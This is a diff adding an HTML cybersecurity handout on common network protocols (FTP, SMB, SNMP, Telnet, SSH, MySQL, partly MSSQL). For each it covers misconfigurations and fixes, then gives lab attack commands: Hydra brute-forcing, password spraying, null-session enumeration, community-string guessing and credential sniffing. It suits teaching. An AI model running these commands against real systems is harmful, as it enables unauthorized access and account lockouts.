@@ -1,0 +1,646 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Common network protocols · Cybersecurity Fundamentals</title>
+<meta name="description" content="Handout on FTP, SMB, SNMP, Telnet, SSH, MySQL and MSSQL: what each protocol is, how it is used, its common misconfigurations, and a basic lab attack with explained commands.">
+<meta property="og:title" content="Common network protocols · Cybersecurity Fundamentals">
+<meta property="og:description" content="FTP, SMB, SNMP, Telnet, SSH, MySQL and MSSQL: use, misconfigurations, basic attacks and a cheat sheet.">
+<meta property="og:type" content="article">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'><rect width='64' height='64' rx='14' fill='%230d9488'/><path d='M32 12l16 6v12c0 11-7 19-16 22-9-3-16-11-16-22V18z' fill='none' stroke='white' stroke-width='4'/></svg>">
+<style>
+  :root{
+    --ink:#0f172a; --muted:#475569; --line:#e2e8f0; --bg:#ffffff; --soft:#f8fafc;
+    --accent:#0d9488; --accent-soft:#ccfbf1; --red:#dc2626; --red-soft:#fee2e2;
+    --blue:#2563eb; --blue-soft:#dbeafe; --amber:#d97706; --amber-soft:#fef3c7;
+    --code-bg:#0b1220; --code-ink:#e2e8f0; --prompt:#5eead4;
+  }
+  *{box-sizing:border-box}
+  html{font-size:15px}
+  body{margin:0;background:var(--bg);color:var(--ink);font-family:"Inter","Segoe UI",system-ui,-apple-system,Roboto,Arial,sans-serif;line-height:1.6}
+  main{max-width:860px;margin:0 auto;padding:40px 28px 80px}
+  header.cover{border-bottom:3px solid var(--accent);padding-bottom:22px;margin-bottom:10px}
+  header.cover .tag{display:inline-block;font-size:.78rem;letter-spacing:.12em;text-transform:uppercase;color:var(--accent);font-weight:700}
+  header.cover h1{font-size:2.4rem;margin:.2em 0 .1em;line-height:1.15}
+  header.cover p{color:var(--muted);margin:.2em 0 0}
+  nav.toc{background:var(--soft);border:1px solid var(--line);border-radius:10px;padding:14px 20px;margin:22px 0 10px}
+  nav.toc b{font-size:.8rem;letter-spacing:.1em;text-transform:uppercase;color:var(--muted)}
+  nav.toc ol{columns:2;margin:.5em 0 0;padding-left:1.3em}
+  nav.toc a{color:var(--ink);text-decoration:none}
+  nav.toc a:hover{color:var(--accent)}
+  h2{font-size:1.6rem;margin:2.2em 0 .4em;padding-top:.3em;border-top:1px solid var(--line)}
+  h2 .num{color:var(--accent);margin-right:.35em}
+  h2 .badge{font-family:"JetBrains Mono",Consolas,monospace;font-size:.72rem;font-weight:600;background:var(--accent-soft);color:var(--accent);border-radius:999px;padding:3px 10px;margin-left:10px;vertical-align:middle}
+  h3{font-size:1.15rem;margin:1.6em 0 .3em}
+  p{margin:.55em 0}
+  ul,ol{margin:.4em 0 .6em;padding-left:1.4em}
+  li{margin:.15em 0}
+  code{font-family:"JetBrains Mono","Fira Code",Consolas,monospace;font-size:.88em;background:#f1f5f9;border:1px solid var(--line);border-radius:4px;padding:.05em .35em}
+  pre{background:var(--code-bg);color:var(--code-ink);border-radius:8px;padding:14px 16px;overflow-x:auto;font-size:.82rem;line-height:1.5;margin:.8em 0}
+  pre code{background:none;border:0;padding:0;color:inherit;font-size:1em}
+  pre .p{color:var(--prompt);font-weight:600}
+  pre .c{color:#94a3b8}
+  pre .h{color:#fde68a}
+  table{width:100%;border-collapse:collapse;margin:.8em 0;font-size:.92rem}
+  th,td{border:1px solid var(--line);padding:7px 10px;text-align:left;vertical-align:top}
+  th{background:var(--soft);font-weight:600}
+  td code{white-space:nowrap}
+  .note,.tip,.warn{border-left:4px solid;border-radius:6px;padding:10px 14px;margin:1em 0;font-size:.95rem}
+  .note{border-color:var(--blue);background:var(--blue-soft)}
+  .tip{border-color:var(--accent);background:var(--accent-soft)}
+  .warn{border-color:var(--red);background:var(--red-soft)}
+  .lbl{display:block;font-size:.78rem;letter-spacing:.08em;text-transform:uppercase;margin-bottom:2px}
+  .point{border:1px solid var(--line);border-radius:10px;padding:4px 18px 10px;margin:1.1em 0}
+  .point h3{margin-top:.6em;color:var(--ink)}
+  .point h3 .n{display:inline-block;background:var(--ink);color:#fff;border-radius:6px;font-size:.8rem;padding:1px 8px;margin-right:8px;vertical-align:middle}
+  .point.attack h3 .n{background:var(--red)}
+  .point.attack{border-color:#fecaca}
+  .two{display:grid;grid-template-columns:1fr 1fr;gap:16px}
+  .kbd{font-family:"JetBrains Mono",Consolas,monospace;font-size:.85em;border:1px solid #cbd5e1;border-bottom-width:2px;border-radius:4px;padding:0 .35em;background:#fff;white-space:nowrap}
+  .topbar{position:sticky;top:0;z-index:10;background:rgba(255,255,255,.92);backdrop-filter:blur(8px);border-bottom:1px solid var(--line)}
+  .topbar .in{max-width:860px;margin:0 auto;padding:10px 28px;display:flex;align-items:center;justify-content:space-between;gap:12px}
+  .topbar a{color:var(--ink);text-decoration:none;font-weight:600;font-size:.92rem}
+  .topbar a.back:hover{color:var(--accent)}
+  .btn{display:inline-flex;align-items:center;gap:6px;background:var(--accent);color:#fff!important;border-radius:8px;padding:7px 14px;font-size:.88rem}
+  .btn:hover{background:#0f766e}
+  footer{margin-top:3em;border-top:1px solid var(--line);padding-top:14px;color:var(--muted);font-size:.85rem}
+  @media (max-width:640px){nav.toc ol{columns:1}.two{grid-template-columns:1fr}header.cover h1{font-size:1.9rem}}
+  @page{size:A4;margin:16mm 14mm 16mm}
+  @media print{
+    .topbar{display:none}
+    html{font-size:12.2px}
+    main{max-width:none;padding:0}
+    h2{margin-top:1.4em}
+    h2.pb{break-before:page}
+    h2,h3,h4{break-after:avoid}
+    table,pre,.note,.tip,.warn,.point{break-inside:avoid}
+    pre{white-space:pre-wrap;word-break:break-word}
+    a{color:inherit;text-decoration:none}
+    nav.toc{break-inside:avoid}
+  }
+</style>
+</head>
+<body>
+<div class="topbar"><div class="in">
+  <a class="back" href="../">← Documents</a>
+  <a class="btn" href="#cheat">Jump to cheat sheet</a>
+</div></div>
+<main>
+
+<header class="cover">
+  <span class="tag">Protocols · Misconfigurations · Basic attacks</span>
+  <h1>Common network protocols</h1>
+  <p>For each protocol: what it is, how it is used, what usually goes wrong, and a basic attack against a lab target.</p>
+</header>
+
+<nav class="toc">
+  <b>Contents</b>
+  <ol>
+    <li><a href="#ftp">FTP</a></li>
+    <li><a href="#smb">SMB</a></li>
+    <li><a href="#snmp">SNMP</a></li>
+    <li><a href="#telnet">Telnet</a></li>
+    <li><a href="#ssh">SSH</a></li>
+    <li><a href="#mysql">MySQL</a></li>
+    <li><a href="#mssql">MSSQL</a></li>
+    <li><a href="#cheat">Cheat Sheet</a></li>
+  </ol>
+</nav>
+
+<div class="warn"><span class="lbl">Lab use only</span>Run these commands only against machines you own or are explicitly allowed to test (Hack The Box, TryHackMe, your own VMs). Targets below use lab addresses like <code>10.129.42.253</code>. Brute-forcing on real systems causes account lockouts and is illegal without permission.</div>
+
+<!-- ============================================================ -->
+<h2 id="ftp"><span class="num">01</span>FTP <span class="badge">TCP 21 (+20 data)</span></h2>
+
+<section class="point">
+<h3><span class="n">1</span>What is FTP?</h3>
+<p><b>FTP (File Transfer Protocol)</b> copies files between a client and a server. It uses two channels:</p>
+<ul>
+  <li><b>Control channel</b> (port 21): the commands you type (login, list, download).</li>
+  <li><b>Data channel</b>: carries the actual file. In <b>passive mode</b> (<code>PASV</code>, the default for most clients) the server opens a random high port for it.</li>
+</ul>
+<div class="warn"><span class="lbl">Key weakness</span>FTP sends usernames, passwords and file contents in <b>plaintext</b>. Anyone on the path can read them.</div>
+</section>
+
+<section class="point">
+<h3><span class="n">2</span>How it is used</h3>
+<ul>
+  <li>Uploading website files to a web host.</li>
+  <li>Sharing files between machines or with partners.</li>
+  <li>Automated backups and device firmware transfers.</li>
+</ul>
+<p>Common servers: <b>vsftpd</b>, <b>ProFTPD</b>, <b>FileZilla Server</b>, Windows IIS FTP. A secure alternative is <b>SFTP</b> (over SSH) or <b>FTPS</b> (FTP over TLS).</p>
+<p>FTP is just text commands. You can talk to it directly to see that:</p>
+<pre><code><span class="p">user@lab:~$</span> nc 10.129.42.253 21
+<span class="h">220 (vsFTPd 3.0.3)</span>
+<span class="p">USER</span> anonymous
+<span class="p">PASS</span> anything
+<span class="p">LIST</span>            <span class="c"># list files in the current folder</span>
+<span class="p">QUIT</span></code></pre>
+<table>
+  <tr><th>Command</th><th>Meaning</th></tr>
+  <tr><td><code>USER</code> / <code>PASS</code></td><td>Send username and password</td></tr>
+  <tr><td><code>LIST</code></td><td>Show files in the current directory</td></tr>
+  <tr><td><code>CWD</code></td><td>Change directory</td></tr>
+  <tr><td><code>RETR</code></td><td>Download a file</td></tr>
+  <tr><td><code>STOR</code></td><td>Upload a file</td></tr>
+  <tr><td><code>QUIT</code></td><td>Close the session</td></tr>
+</table>
+</section>
+
+<section class="point">
+<h3><span class="n">3</span>Misconfigurations &amp; basic vulnerabilities</h3>
+<ul>
+  <li><b>Anonymous login enabled</b>: anyone can log in as <code>anonymous</code> and read files.</li>
+  <li><b>Writable anonymous folder</b>: attackers upload files. If the FTP folder overlaps a web folder, they can upload a web shell.</li>
+  <li><b>Weak or default passwords</b>: easy to brute-force.</li>
+  <li><b>Plaintext traffic</b>: credentials can be sniffed on the same network.</li>
+  <li><b>Old, vulnerable versions</b>: for example, vsftpd 2.3.4 shipped with a backdoor in 2011.</li>
+</ul>
+<div class="tip"><span class="lbl">Fix</span>Disable anonymous access, use SFTP or FTPS, enforce strong passwords, and jail users to their own folder (chroot).</div>
+</section>
+
+<section class="point attack">
+<h3><span class="n">4</span>Basic attack</h3>
+<p><b>Step 1: check for anonymous login with Nmap.</b></p>
+<pre><code><span class="p">user@lab:~$</span> nmap -sV -p21 --script ftp-anon,ftp-syst 10.129.42.253</code></pre>
+<table>
+  <tr><th>Part</th><th>Meaning</th></tr>
+  <tr><td><code>-sV</code></td><td>Detect the service name and version</td></tr>
+  <tr><td><code>-p21</code></td><td>Only check port 21</td></tr>
+  <tr><td><code>--script ftp-anon</code></td><td>Tries anonymous login and reports the result</td></tr>
+  <tr><td><code>--script ftp-syst</code></td><td>Asks the server what system it runs</td></tr>
+</table>
+
+<p><b>Step 2: log in and look around.</b></p>
+<pre><code><span class="p">user@lab:~$</span> ftp 10.129.42.253
+Name: <span class="h">anonymous</span>            <span class="c"># username</span>
+Password:                     <span class="c"># press Enter (empty password)</span>
+ftp&gt; ls                       <span class="c"># list files</span>
+ftp&gt; cd pub                   <span class="c"># change folder</span>
+ftp&gt; get notes.txt            <span class="c"># download a file</span>
+ftp&gt; bye</code></pre>
+
+<p><b>Step 3 (if anonymous is off): brute-force with Hydra.</b></p>
+<pre><code><span class="p">user@lab:~$</span> hydra -L users.txt -P passwords.txt ftp://10.129.42.253 -t 4</code></pre>
+<table>
+  <tr><th>Part</th><th>Meaning</th></tr>
+  <tr><td><code>-L users.txt</code></td><td>List of usernames to try</td></tr>
+  <tr><td><code>-P passwords.txt</code></td><td>List of passwords to try</td></tr>
+  <tr><td><code>ftp://</code></td><td>Protocol to attack</td></tr>
+  <tr><td><code>-t 4</code></td><td>4 parallel attempts (keep it low to avoid lockouts)</td></tr>
+</table>
+<p><b>Step 4:</b> read what you found. Credentials in files are often reused on other services (SSH, SMB, MySQL). Try them there.</p>
+</section>
+
+<!-- ============================================================ -->
+<h2 id="smb"><span class="num">02</span>SMB <span class="badge">TCP 445 (139 NetBIOS)</span></h2>
+
+<section class="point">
+<h3><span class="n">1</span>What is SMB?</h3>
+<p><b>SMB (Server Message Block)</b> is the Windows protocol for <b>file and printer sharing</b>. It also carries remote administration traffic (named pipes, <code>IPC$</code>). On Linux, the equivalent is <b>Samba</b>.</p>
+<ul>
+  <li><b>SMBv1</b>: very old and insecure. Should be disabled.</li>
+  <li><b>SMBv2 / SMBv3</b>: current versions, with signing and encryption options.</li>
+</ul>
+</section>
+
+<section class="point">
+<h3><span class="n">2</span>How it is used</h3>
+<ul>
+  <li>Shared folders on a company network, e.g. <code>\\fileserver\finance</code>.</li>
+  <li>Network printers and printer drivers.</li>
+  <li>Domain logon scripts and Group Policy (the <code>SYSVOL</code> share).</li>
+  <li>Remote admin tools such as PsExec and WMI-based management.</li>
+</ul>
+</section>
+
+<section class="point">
+<h3><span class="n">3</span>Misconfigurations &amp; basic vulnerabilities</h3>
+<ul>
+  <li><b>Null or guest sessions allowed</b>: shares and user lists can be read with no password.</li>
+  <li><b>Open shares</b>: shares with <code>Everyone: Full Control</code> let anyone write or delete.</li>
+  <li><b>Sensitive files in shares</b>: files like <code>passwords.txt</code>, backups, or scripts with embedded credentials.</li>
+  <li><b>SMBv1 enabled</b>: exposes old critical bugs. <b>EternalBlue (MS17-010)</b> is the famous one, used by the WannaCry ransomware.</li>
+  <li><b>SMB signing not required</b>: enables NTLM relay attacks.</li>
+  <li><b>Password reuse</b>: the same local admin password on many machines lets one hash or password open them all.</li>
+</ul>
+<div class="tip"><span class="lbl">Fix</span>Disable SMBv1, require SMB signing, remove <code>Everyone</code> permissions, and give each machine a unique local admin password (LAPS).</div>
+</section>
+
+<section class="point attack">
+<h3><span class="n">4</span>Basic attack</h3>
+<p><b>Step 1: check the protocol version, signing and known vulnerabilities.</b></p>
+<pre><code><span class="p">user@lab:~$</span> nmap -p445 --script smb-protocols,smb2-security-mode,smb-vuln-ms17-010 10.129.42.253</code></pre>
+<table>
+  <tr><th>Script</th><th>What it tells you</th></tr>
+  <tr><td><code>smb-protocols</code></td><td>Which SMB versions are enabled (look for SMBv1)</td></tr>
+  <tr><td><code>smb2-security-mode</code></td><td>Whether message signing is required</td></tr>
+  <tr><td><code>smb-vuln-ms17-010</code></td><td>Checks for the EternalBlue vulnerability</td></tr>
+</table>
+
+<p><b>Step 2: list shares with no password (null session).</b></p>
+<pre><code><span class="p">user@lab:~$</span> smbclient -N -L //10.129.42.253</code></pre>
+<p>Same check with <b>NetExec</b> (<code>nxc</code>, the successor of CrackMapExec), which also shows access rights:</p>
+<pre><code><span class="p">user@lab:~$</span> nxc smb 10.129.42.253 -u '' -p '' --shares</code></pre>
+
+<p><b>Step 3: enumerate users and policies.</b></p>
+<pre><code><span class="p">user@lab:~$</span> enum4linux-ng -A 10.129.42.253</code></pre>
+<p><code>-A</code> runs every simple check: users, shares, password policy and OS info.</p>
+
+<p><b>Step 4: open a share with credentials you found.</b></p>
+<pre><code><span class="p">user@lab:~$</span> smbclient -U bob //10.129.42.253/users
+Password for [WORKGROUP\bob]:
+smb: \&gt; ls
+smb: \&gt; cd bob
+smb: \bob\&gt; get passwords.txt
+smb: \bob\&gt; exit</code></pre>
+<table>
+  <tr><th>Part</th><th>Meaning</th></tr>
+  <tr><td><code>-N</code></td><td>No password (anonymous/guest)</td></tr>
+  <tr><td><code>-L</code></td><td>List the shares on the server</td></tr>
+  <tr><td><code>-U bob</code></td><td>Log in as user <code>bob</code> (it asks for the password)</td></tr>
+  <tr><td><code>//host/share</code></td><td>The share to open</td></tr>
+  <tr><td><code>get</code> / <code>exit</code></td><td>Download a file / leave the shell</td></tr>
+</table>
+
+<p><b>Optional: mount the share like a local folder.</b></p>
+<pre><code><span class="p">user@lab:~$</span> sudo mount -t cifs //10.129.42.253/users /mnt/smb -o username=bob
+<span class="p">user@lab:~$</span> ls /mnt/smb</code></pre>
+<p><code>mount -t cifs</code> mounts the share with the CIFS (SMB) driver. Needs the <code>cifs-utils</code> package.</p>
+
+<p><b>Step 5 (if you have a valid password): password spraying.</b> Try one password across many usernames instead of many passwords on one user. This avoids lockouts.</p>
+<pre><code><span class="p">user@lab:~$</span> nxc smb 10.129.42.253 -u users.txt -p 'Spring2026!' --continue-on-success</code></pre>
+</section>
+
+<!-- ============================================================ -->
+<h2 id="snmp"><span class="num">03</span>SNMP <span class="badge">UDP 161</span></h2>
+
+<section class="point">
+<h3><span class="n">1</span>What is SNMP?</h3>
+<p><b>SNMP (Simple Network Management Protocol)</b> monitors and manages network devices: routers, switches, printers, servers. Each device exposes a tree of values called <b>OIDs</b> (for example, the hostname or the list of running processes).</p>
+<ul>
+  <li><b>SNMPv1 / v2c</b>: authenticate with a <b>community string</b> that travels in <b>plaintext</b>.</li>
+  <li><b>SNMPv3</b>: adds real authentication and encryption.</li>
+</ul>
+<p>Community strings act as passwords: <code>public</code> usually means read-only, <code>private</code> usually means read-write.</p>
+</section>
+
+<section class="point">
+<h3><span class="n">2</span>How it is used</h3>
+<ul>
+  <li>Monitoring tools such as Nagios, Zabbix and PRTG collect CPU, memory and traffic stats.</li>
+  <li>Network inventory: which devices exist and what they run.</li>
+  <li>Remote configuration (when write access is enabled).</li>
+</ul>
+</section>
+
+<section class="point">
+<h3><span class="n">3</span>Misconfigurations &amp; basic vulnerabilities</h3>
+<ul>
+  <li><b>Default community strings</b>: <code>public</code> and <code>private</code> are the first things attackers try.</li>
+  <li><b>SNMPv1 / v2c still enabled</b>: the community string is sent in plaintext, so anyone sniffing the network gets it.</li>
+  <li><b>Write access (RW)</b>: an attacker can change device configuration.</li>
+  <li><b>Information leaks</b>: running processes (sometimes with passwords in their arguments), network interfaces, routes, installed software and, on Windows, user accounts.</li>
+  <li><b>Exposed to the internet</b>: SNMP on UDP 161 should never be reachable from outside.</li>
+</ul>
+<div class="tip"><span class="lbl">Fix</span>Use SNMPv3 with authentication, change the default strings, use read-only access, and filter UDP 161 with a firewall.</div>
+</section>
+
+<section class="point attack">
+<h3><span class="n">4</span>Basic attack</h3>
+<p><b>Step 1: find SNMP. It runs over UDP, so a normal TCP scan misses it.</b></p>
+<pre><code><span class="p">user@lab:~$</span> sudo nmap -sU -p161 --script snmp-info 10.129.42.253</code></pre>
+<table>
+  <tr><th>Part</th><th>Meaning</th></tr>
+  <tr><td><code>sudo</code></td><td>UDP scans need root</td></tr>
+  <tr><td><code>-sU</code></td><td>UDP scan</td></tr>
+  <tr><td><code>-p161</code></td><td>The SNMP port</td></tr>
+  <tr><td><code>--script snmp-info</code></td><td>Reads basic device info if the community string works</td></tr>
+</table>
+
+<p><b>Step 2: guess the community string.</b></p>
+<pre><code><span class="p">user@lab:~$</span> onesixtyone -c community.txt 10.129.42.253
+10.129.42.253 [public] Linux gs-svcscan 5.4.0-66-generic ...</code></pre>
+<p><code>onesixtyone</code> tries each string in <code>community.txt</code> and prints the ones that get an answer.</p>
+
+<p><b>Step 3: dump everything with the valid string.</b></p>
+<pre><code><span class="p">user@lab:~$</span> snmpwalk -v2c -c public 10.129.42.253</code></pre>
+<table>
+  <tr><th>Part</th><th>Meaning</th></tr>
+  <tr><td><code>snmpwalk</code></td><td>Walks the whole OID tree and prints every value</td></tr>
+  <tr><td><code>-v2c</code></td><td>Use SNMP version 2c</td></tr>
+  <tr><td><code>-c public</code></td><td>Community string to use</td></tr>
+</table>
+
+<p><b>Step 4: look for interesting data.</b> Running processes often reveal passwords passed on the command line.</p>
+<pre><code><span class="p">user@lab:~$</span> snmpwalk -v2c -c public 10.129.42.253 1.3.6.1.2.1.25.4.2.1.2   <span class="c"># running process names</span>
+<span class="p">user@lab:~$</span> snmp-check 10.129.42.253 -c public                          <span class="c"># formatted summary</span></code></pre>
+<p>The OID <code>1.3.6.1.2.1.25.4.2.1.2</code> is the list of running process names. <code>snmp-check</code> prints the same data in a readable report.</p>
+</section>
+
+<!-- ============================================================ -->
+<h2 id="telnet"><span class="num">04</span>Telnet <span class="badge">TCP 23</span></h2>
+
+<section class="point">
+<h3><span class="n">1</span>What is Telnet?</h3>
+<p><b>Telnet</b> gives you a remote terminal on another machine, like SSH, but with <b>no encryption at all</b>. Your username, password and every keystroke travel in cleartext. SSH replaced it for that reason.</p>
+</section>
+
+<section class="point">
+<h3><span class="n">2</span>How it is used</h3>
+<ul>
+  <li>Old routers, switches and firewalls with a management console.</li>
+  <li>IoT devices, IP cameras and printers.</li>
+  <li>Industrial and legacy systems that were never upgraded.</li>
+</ul>
+<p>Telnet still exists because many embedded devices only support it.</p>
+</section>
+
+<section class="point">
+<h3><span class="n">3</span>Misconfigurations &amp; basic vulnerabilities</h3>
+<ul>
+  <li><b>Cleartext credentials</b>: anyone on the same network can capture them with a sniffer.</li>
+  <li><b>Default vendor passwords</b>: many routers and cameras ship with <code>admin/admin</code> or similar.</li>
+  <li><b>No login rate limit</b>: unlimited guesses.</li>
+  <li><b>Exposed to the internet</b>: a router with Telnet open to the world is a common entry point.</li>
+</ul>
+<div class="tip"><span class="lbl">Fix</span>Disable Telnet, use SSH, change default passwords on first boot, and keep management ports off untrusted networks.</div>
+</section>
+
+<section class="point attack">
+<h3><span class="n">4</span>Basic attack</h3>
+<p><b>Step 1: confirm Telnet and read the banner.</b></p>
+<pre><code><span class="p">user@lab:~$</span> nmap -sV -p23 10.129.42.253
+<span class="p">user@lab:~$</span> nc -nv 10.129.42.253 23</code></pre>
+<p>Nmap gives the service version. <code>nc</code> shows the login banner as text.</p>
+
+<p><b>Step 2: log in manually and try default credentials.</b></p>
+<pre><code><span class="p">user@lab:~$</span> telnet 10.129.42.253 23
+Username: <span class="h">admin</span>
+Password: <span class="c"># try vendor defaults first</span></code></pre>
+
+<p><b>Step 3: brute-force if defaults fail.</b></p>
+<pre><code><span class="p">user@lab:~$</span> hydra -l admin -P passwords.txt telnet://10.129.42.253 -t 4</code></pre>
+<table>
+  <tr><th>Part</th><th>Meaning</th></tr>
+  <tr><td><code>-l admin</code></td><td>One username to test</td></tr>
+  <tr><td><code>-P passwords.txt</code></td><td>Password list</td></tr>
+  <tr><td><code>telnet://</code></td><td>Protocol to attack</td></tr>
+</table>
+
+<p><b>Step 4: see why Telnet is dangerous (sniffing).</b> Run this on the lab network while someone logs in to Telnet, and watch the password appear in plain text:</p>
+<pre><code><span class="p">user@lab:~$</span> sudo tcpdump -i tun0 -A 'port 23'</code></pre>
+<table>
+  <tr><th>Part</th><th>Meaning</th></tr>
+  <tr><td><code>-i tun0</code></td><td>Capture on the lab VPN interface</td></tr>
+  <tr><td><code>-A</code></td><td>Print packet contents as ASCII text</td></tr>
+  <tr><td><code>'port 23'</code></td><td>Only Telnet traffic</td></tr>
+</table>
+</section>
+
+<!-- ============================================================ -->
+<h2 id="ssh"><span class="num">05</span>SSH <span class="badge">TCP 22</span></h2>
+
+<section class="point">
+<h3><span class="n">1</span>What is SSH?</h3>
+<p><b>SSH (Secure Shell)</b> is an encrypted remote shell. It also transfers files (<code>scp</code>, <code>sftp</code>). You log in with a <b>password</b> or a <b>key pair</b>: a private key stays on your machine, and the server stores the matching public key.</p>
+</section>
+
+<section class="point">
+<h3><span class="n">2</span>How it is used</h3>
+<ul>
+  <li>Administrators manage Linux servers and network devices.</li>
+  <li>Developers push code to Git servers over SSH.</li>
+  <li>Automation tools and backups connect with keys.</li>
+</ul>
+</section>
+
+<section class="point">
+<h3><span class="n">3</span>Misconfigurations &amp; basic vulnerabilities</h3>
+<ul>
+  <li><b>Password login allowed</b>: opens the door to brute-force attacks.</li>
+  <li><b>Root login allowed</b> (<code>PermitRootLogin yes</code>): attackers only need to guess one account.</li>
+  <li><b>Weak or reused passwords</b>.</li>
+  <li><b>Private keys left readable</b>: an <code>id_rsa</code> file in a backup or web folder gives full login.</li>
+  <li><b>Outdated OpenSSH</b>: old versions have known bugs, including user enumeration (CVE-2018-15473 in versions below 7.7).</li>
+  <li><b>Weak algorithms enabled</b>: old ciphers and key exchanges that should be removed.</li>
+</ul>
+<div class="tip"><span class="lbl">Fix</span>Set <code>PasswordAuthentication no</code> and <code>PermitRootLogin no</code> in <code>/etc/ssh/sshd_config</code>, use keys, update OpenSSH, and add Fail2ban.</div>
+</section>
+
+<section class="point attack">
+<h3><span class="n">4</span>Basic attack</h3>
+<p><b>Step 1: see which login methods the server allows and which algorithms it uses.</b></p>
+<pre><code><span class="p">user@lab:~$</span> nmap -sV -p22 --script ssh-auth-methods 10.129.42.253
+<span class="p">user@lab:~$</span> ssh-audit 10.129.42.253</code></pre>
+<p><code>ssh-auth-methods</code> shows whether <code>password</code> or <code>publickey</code> is accepted. <code>ssh-audit</code> lists weak algorithms and old versions.</p>
+
+<p><b>Step 2: brute-force a password (only when password login is allowed).</b></p>
+<pre><code><span class="p">user@lab:~$</span> hydra -l bob -P passwords.txt ssh://10.129.42.253 -t 4</code></pre>
+<table>
+  <tr><th>Part</th><th>Meaning</th></tr>
+  <tr><td><code>-l bob</code></td><td>Username to test</td></tr>
+  <tr><td><code>-P passwords.txt</code></td><td>Password list</td></tr>
+  <tr><td><code>ssh://</code></td><td>Protocol to attack</td></tr>
+  <tr><td><code>-t 4</code></td><td>Parallel attempts (keep low; SSH servers often rate-limit)</td></tr>
+</table>
+
+<p><b>Step 3: log in with a key you found.</b> SSH refuses private keys that others can read, so fix the permissions first.</p>
+<pre><code><span class="p">user@lab:~$</span> chmod 600 id_rsa                   <span class="c"># owner-only read/write</span>
+<span class="p">user@lab:~$</span> ssh -i id_rsa bob@10.129.42.253</code></pre>
+<table>
+  <tr><th>Part</th><th>Meaning</th></tr>
+  <tr><td><code>chmod 600</code></td><td>Only the owner can read/write the key file</td></tr>
+  <tr><td><code>-i id_rsa</code></td><td>Use this private key for login</td></tr>
+  <tr><td><code>bob@host</code></td><td>User and server to connect to</td></tr>
+</table>
+
+<p><b>Step 4: check your access once inside.</b></p>
+<pre><code><span class="p">bob@lab:~$</span> id          <span class="c"># who am I, which groups?</span>
+<span class="p">bob@lab:~$</span> sudo -l      <span class="c"># which commands can I run as root?</span></code></pre>
+</section>
+
+<!-- ============================================================ -->
+<h2 id="mysql"><span class="num">06</span>MySQL <span class="badge">TCP 3306</span></h2>
+
+<section class="point">
+<h3><span class="n">1</span>What is MySQL?</h3>
+<p><b>MySQL</b> is one of the most popular open-source <b>relational databases</b>. Data sits in tables, and clients connect over the network with accounts in the form <code>user@host</code>.</p>
+</section>
+
+<section class="point">
+<h3><span class="n">2</span>How it is used</h3>
+<ul>
+  <li>The database behind web apps such as WordPress and Joomla.</li>
+  <li>Internal applications and reporting tools.</li>
+  <li>Often the most valuable data on a server: customers, accounts, passwords.</li>
+</ul>
+</section>
+
+<section class="point">
+<h3><span class="n">3</span>Misconfigurations &amp; basic vulnerabilities</h3>
+<ul>
+  <li><b>Root with an empty password</b>: the classic mistake, still found on test and forgotten servers.</li>
+  <li><b>Listening on all interfaces</b> (<code>bind-address = 0.0.0.0</code>): the database is reachable from the whole network.</li>
+  <li><b>Remote root login</b> (<code>root@'%'</code>): root can connect from any host.</li>
+  <li><b>Anonymous accounts</b> with an empty username.</li>
+  <li><b>Credentials in app config files</b>: <code>wp-config.php</code>, <code>.env</code> or <code>config.php</code> often hold the database password.</li>
+  <li><b>Over-privileged users</b>: the <code>FILE</code> privilege lets a user read files from the server.</li>
+</ul>
+<div class="tip"><span class="lbl">Fix</span>Bind to <code>127.0.0.1</code> unless remote access is needed, run <code>mysql_secure_installation</code>, and give each app its own user with minimum privileges.</div>
+</section>
+
+<section class="point attack">
+<h3><span class="n">4</span>Basic attack</h3>
+<p><b>Step 1: check the version and whether root has an empty password.</b></p>
+<pre><code><span class="p">user@lab:~$</span> nmap -sV -p3306 --script mysql-info,mysql-empty-password 10.129.42.253</code></pre>
+
+<p><b>Step 2: connect. No <code>-p</code> means "no password".</b></p>
+<pre><code><span class="p">user@lab:~$</span> mysql -h 10.129.42.253 -u root          <span class="c"># try an empty password</span>
+<span class="p">user@lab:~$</span> mysql -h 10.129.42.253 -u root -p       <span class="c"># asks for a password</span></code></pre>
+<table>
+  <tr><th>Part</th><th>Meaning</th></tr>
+  <tr><td><code>-h</code></td><td>Host to connect to</td></tr>
+  <tr><td><code>-u root</code></td><td>Username</td></tr>
+  <tr><td><code>-p</code></td><td>Ask for the password interactively (leave it out to try an empty one)</td></tr>
+</table>
+
+<p><b>Step 3: brute-force if needed.</b></p>
+<pre><code><span class="p">user@lab:~$</span> hydra -l root -P passwords.txt mysql://10.129.42.253 -t 4</code></pre>
+
+<p><b>Step 4: explore once logged in (SQL commands).</b></p>
+<pre><code>mysql&gt; <span class="p">SHOW DATABASES;</span>                    <span class="c"># list all databases</span>
+mysql&gt; <span class="p">USE webapp;</span>                       <span class="c"># switch to one</span>
+mysql&gt; <span class="p">SHOW TABLES;</span>                      <span class="c"># list its tables</span>
+mysql&gt; <span class="p">SELECT * FROM users LIMIT 5;</span>      <span class="c"># peek at 5 rows</span>
+mysql&gt; <span class="p">SELECT user, host FROM mysql.user;</span>  <span class="c"># list accounts (needs privilege)</span></code></pre>
+<table>
+  <tr><th>Command</th><th>Meaning</th></tr>
+  <tr><td><code>SHOW DATABASES;</code></td><td>Lists every database on the server</td></tr>
+  <tr><td><code>USE name;</code></td><td>Selects a database to work in</td></tr>
+  <tr><td><code>SHOW TABLES;</code></td><td>Lists the tables in the current database</td></tr>
+  <tr><td><code>SELECT * FROM t LIMIT 5;</code></td><td>Reads the first 5 rows of table <code>t</code></td></tr>
+  <tr><td><code>SELECT user, host FROM mysql.user;</code></td><td>Lists database accounts and where they can log in from</td></tr>
+</table>
+</section>
+
+<!-- ============================================================ -->
+<h2 id="mssql"><span class="num">07</span>MSSQL <span class="badge">TCP 1433 · UDP 1434</span></h2>
+
+<section class="point">
+<h3><span class="n">1</span>What is MSSQL?</h3>
+<p><b>MSSQL (Microsoft SQL Server)</b> is Microsoft's relational database. It supports two login types: <b>Windows accounts</b> (domain users) and <b>SQL logins</b> (its own usernames). The built-in super-admin SQL login is called <b>sa</b>.</p>
+<p><b>UDP 1434</b> is the SQL Browser service. It tells clients which port each database instance uses.</p>
+</section>
+
+<section class="point">
+<h3><span class="n">2</span>How it is used</h3>
+<ul>
+  <li>Back end for .NET and Windows business applications.</li>
+  <li>Reporting and analytics (SSRS, SSIS).</li>
